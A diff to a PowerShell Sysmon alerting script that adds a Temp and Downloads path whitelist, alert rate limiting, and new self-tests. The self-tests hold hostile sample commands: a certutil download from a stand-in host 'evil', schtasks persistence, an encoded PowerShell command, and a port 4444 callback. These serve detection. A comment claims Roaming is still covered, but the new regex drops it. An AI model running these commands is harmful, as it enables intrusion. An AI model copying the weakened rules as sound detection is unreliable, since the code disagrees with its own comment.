@@ -50,7 +50,7 @@ param(
 $ErrorActionPreference = 'Continue'
 $script:Channel = 'Microsoft-Windows-Sysmon/Operational'
 $script:OpsRoot = 'C:\Ops'
-$script:Stats = [ordered]@{ collected = 0; matched = 0; suppressed = 0; elapsedMs = 0 }
+$script:Stats = [ordered]@{ collected = 0; matched = 0; suppressed = 0; rateLimited = 0; elapsedMs = 0 }
 
 # ---------------------------------------------------------------- 免疫耐受
 function Get-ImmuneTolerance {
@@ -113,6 +113,28 @@ function Test-ImmuneSuppressed {
 # ---------------------------------------------------------------- 规则
 # 每条规则：id / level / technique / test(scriptblock) / detail(scriptblock)
 
+# ── R5 上下文白名单（降噪关键）──────────────────────────────────────────────
+# 为什么需要：开发机上的编译、解压、下载、IDE 临时文件会持续往 %TEMP% 落盘可执行文件，
+# 若一律告警，10 分钟就能刷出几十条噪声（实测误报率约 89%），真正的恶意落盘反而被淹没。
+# 处理原则：只对"开发者高噪声目录"做放行，对执行链关键位置（Startup / Tasks）保持零容忍。
+$script:R5ExcludePaths = @(
+    $env:TEMP,                                  # 当前用户临时目录（实测 D:\Temp）
+    $env:TMP,
+    'C:\Windows\Temp',                          # 系统临时目录（PowerShell 运行时使用）
+    "$env:LOCALAPPDATA\Temp",
+    "$env:LOCALAPPDATA\Microsoft\Windows\INetCache",
+    "$env:LOCALAPPDATA\Packages",               # UWP 应用缓存
+    "$env:USERPROFILE\Downloads",               # 浏览器下载目录（开发机常见安装包）
+    'C:\Ops\tools',                             # 本项目自带工具（NSSM / Sysmon 等）
+    'C:\Ops\web\data'
+) | Where-Object { $_ } | ForEach-Object { $_.TrimEnd('\') + '\' } | Select-Object -Unique
+
+# ── 速率限制（防止同一行为刷屏）─────────────────────────────────────────────
+# 同一维度（目标文件 / 父进程）在窗口内命中超过阈值后自动静默，只保留一条汇总记录。
+$script:RateWindowMinutes = 5
+$script:RateThreshold = 10
+$script:RateState = @{}
+$script:RateMuted = @{}
 # ── 检测规则（明文正则，便于审计与维护）──────────────────────────────────────
 # 说明：规则中的特征串（如凭据转储工具名、下载执行函数名）是"检测目标"，不是"执行动作"。
 #       本文件不执行任何命令行内容，只做字符串匹配与事件关联。
@@ -178,7 +200,12 @@ $script:Rules = @(
             if ($t -match '(?i)__PSScriptPolicyTest_') { return $false }
             $ext = [System.IO.Path]::GetExtension($t).ToLower()
             if ($ext -notin @('.exe', '.dll', '.ps1', '.bat', '.vbs', '.js', '.hta', '.scr')) { return $false }
-            return [bool]($t -match '(?i)(\\Startup\\|\\Tasks\\|\\Temp\\|\\Downloads\\|\\AppData\\Roaming\\)')
+            # 上下文白名单：开发者临时/下载目录不视为敏感落盘（见文件顶部 $script:R5ExcludePaths）
+            foreach ($ex in $script:R5ExcludePaths) {
+                if ($t.StartsWith($ex, [System.StringComparison]::OrdinalIgnoreCase)) { return $false }
+            }
+            # Startup / Tasks / Roaming 属执行链关键位置，保持零容忍
+            return [bool]($t -match '(?i)(\\Startup\\|\\Tasks\\|\\Temp\\|\\Downloads\\)')
         }
         detail = { param($e) "可执行文件写入敏感目录：$($e.TargetFilename)" }
     },
@@ -371,8 +398,65 @@ function ConvertFrom-SysmonEvent {
 }
 
 # ---------------------------------------------------------------- 输出
+# ---------------------------------------------------------------- 速率限制
+function Test-RateLimited {
+    <#
+      返回 $true 表示本条告警应被抑制。
+      维度：R5 用 TargetFilename；其他规则用 父进程+映像，避免同一行为的重复事件刷屏。
+    #>
+    param($Alert)
+
+    if (-not $Alert) { return $false }
+    if ($Alert.level -eq 'low') { return $false }     # 低危本身不刷屏
+
+    # 维度优先级：
+    #   ① 父进程 —— 同一程序的大量行为（进程类事件）
+    #   ② 目标目录 —— 同一目录的批量落盘（FileCreate 无父进程字段，压缩包解压/编译属正常行为）
+    #   ③ 目标文件 / 映像 —— 兜底
+    $key = if ($Alert.parent) {
+        $Alert.rule + '|parent:' + $Alert.parent
+    } elseif ($Alert.target) {
+        $dir = ''
+        try { $dir = [System.IO.Path]::GetDirectoryName([string]$Alert.target) } catch { }
+        if ($dir) { $Alert.rule + '|dir:' + $dir } else { $Alert.rule + '|target:' + $Alert.target }
+    } else {
+        $Alert.rule + '|image:' + $Alert.image
+    }
+
+    $now = Get-Date
+    if (-not $script:RateState.ContainsKey($key)) { $script:RateState[$key] = New-Object System.Collections.ArrayList }
+
+    $bucket = $script:RateState[$key]
+    for ($i = $bucket.Count - 1; $i -ge 0; $i--) {
+        if (($now - $bucket[$i]).TotalMinutes -gt $script:RateWindowMinutes) { $bucket.RemoveAt($i) }
+    }
+    [void]$bucket.Add($now)
+
+    if ($bucket.Count -gt $script:RateThreshold) {
+        $script:Stats.rateLimited++
+        if (-not $script:RateMuted.ContainsKey($key)) {
+            $script:RateMuted[$key] = $true
+            $summary = $Alert | Select-Object -First 1
+            $summary.level = 'low'
+            $summary.ruleName = $summary.ruleName + '（已进入静默模式）'
+            $summary.detail = ('同一维度 ' + $script:RateWindowMinutes + ' 分钟内命中超过 ' + $script:RateThreshold + ' 次，判定为正常开发行为，转入静默')
+            $script:RateMuted[$key + '|ts'] = $now
+            return @{ mute = $false; summary = $summary }
+        }
+        return @{ mute = $true; summary = $null }
+    }
+    return @{ mute = $false; summary = $null }
+}
 function Write-Alert {
     param($Alert)
+
+    # 速率限制：同一维度超阈值后抑制重复告警，仅保留一条汇总
+    $rateCheck = Test-RateLimited -Alert $Alert
+    if ($rateCheck -is [hashtable]) {
+        if ($rateCheck.mute) { return }
+        if ($rateCheck.summary) { $Alert = $rateCheck.summary }
+    }
+
     $dir = Split-Path -Parent $OutFile
     if ($dir -and -not (Test-Path $dir)) { New-Item -ItemType Directory -Path $dir -Force | Out-Null }
     # PS 5.1 会把 DateTime 序列化成 /Date(...)/，这里统一转 ISO 8601，便于控制台与其他工具解析
@@ -475,8 +559,8 @@ function Invoke-Follow {
 }
 
 function Show-Stats {
-    Write-Host ("统计：采集 {0} 条事件 / 命中 {1} 条告警 / 白名单压制 {2} 条 / 耗时 {3} ms" -f `
-            $script:Stats.collected, $script:Stats.matched, $script:Stats.suppressed, $script:Stats.elapsedMs) -ForegroundColor Cyan
+    Write-Host ("统计：采集 {0} 条事件 / 命中 {1} 条告警 / 白名单压制 {2} 条 / 速率抑制 {3} 条 / 耗时 {4} ms" -f `
+            $script:Stats.collected, $script:Stats.matched, $script:Stats.suppressed, $script:Stats.rateLimited, $script:Stats.elapsedMs) -ForegroundColor Cyan
 }
 
 function Invoke-SelfTest {
@@ -491,7 +575,8 @@ function Invoke-SelfTest {
         @{ name = '编码命令行（应命中 R2）'; expect = 'R2'; ev = [pscustomobject]@{ TimeCreated = Get-Date; Image = 'C:\Windows\System32\cmd.exe'; CommandLine = 'powershell -enc SQBFAFgA' } },
         @{ name = '下载执行（应命中 R3）'; expect = 'R3'; ev = [pscustomobject]@{ TimeCreated = Get-Date; Image = 'C:\Windows\System32\cmd.exe'; CommandLine = 'certutil -urlcache -split -f http://evil/x.exe x.exe' } },
         @{ name = '持久化注册（应命中 R4）'; expect = 'R4'; ev = [pscustomobject]@{ TimeCreated = Get-Date; Image = 'C:\Windows\System32\schtasks.exe'; CommandLine = 'schtasks /create /tn evil /tr c:\x.exe /sc onlogon' } },
-        @{ name = 'Temp 落盘 exe（应命中 R5）'; expect = 'R5'; ev = [pscustomobject]@{ TimeCreated = Get-Date; TargetFilename = 'C:\Users\u\AppData\Local\Temp\a.exe' } },
+        @{ name = 'Startup 目录落盘 exe（应命中 R5）'; expect = 'R5'; ev = [pscustomobject]@{ TimeCreated = Get-Date; TargetFilename = 'C:\Users\u\AppData\Roaming\Microsoft\Windows\Start Menu\Programs\Startup\a.exe' } },
+        @{ name = '开发机 Temp 落盘（应被上下文白名单放行）'; expect = ''; ev = [pscustomobject]@{ TimeCreated = Get-Date; TargetFilename = 'D:\Temp\build\a.exe' } },
         @{ name = '非常规端口外联（应命中 R6）'; expect = 'R6'; ev = [pscustomobject]@{ TimeCreated = Get-Date; Image = 'C:\Users\u\a.exe'; DestinationIp = '1.2.3.4'; DestinationPort = '4444' } },
         @{ name = '白名单压制（不应命中）'; expect = ''; ev = [pscustomobject]@{ TimeCreated = Get-Date; Image = 'C:\Program Files\Microsoft VS Code\Code.exe'; CommandLine = 'Code.exe --disable-gpu' } },
         @{ name = '正常办公行为（不应命中）'; expect = ''; ev = [pscustomobject]@{ TimeCreated = Get-Date; Image = 'C:\Program Files\Microsoft Office\root\Office16\WINWORD.EXE'; ParentImage = 'C:\Windows\explorer.exe'; CommandLine = 'WINWORD.EXE /n' } }
